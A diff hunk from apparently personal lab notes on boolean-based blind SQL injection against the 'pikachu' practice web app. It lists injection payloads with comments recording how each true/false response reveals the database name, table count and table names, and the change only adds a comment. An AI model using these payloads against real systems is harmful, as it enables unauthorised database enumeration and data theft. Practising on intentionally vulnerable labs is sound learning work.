@@ -16,7 +16,7 @@ Cookie: PHPSESSID=xxx; security=low
 1'#                                             # true：闭合成功，exists in the database.
 1' and 1=2#                                     # false：确认 true/false 两种响应
 1' and length(database())=7#                    # true：当前库是 pikachu（7 位）
-1' and substr(database(),1,1)='p'#              # 库名第一位 p
+1' and substr(database(),1,1)='p'#              # 库名第一位 p，库名pikachu
 1' and (select count(table_name) from information_schema.tables where table_schema='pikachu')=2#      # 2 个表
 1' and length((select table_name from information_schema.tables where table_schema='pikachu' limit 1,1))=5#      # 第二个表长 5（users）
 1' and substr((select table_name from information_schema.tables where table_schema='pikachu' limit 1,1),1,1)='u'#    # 表名 users
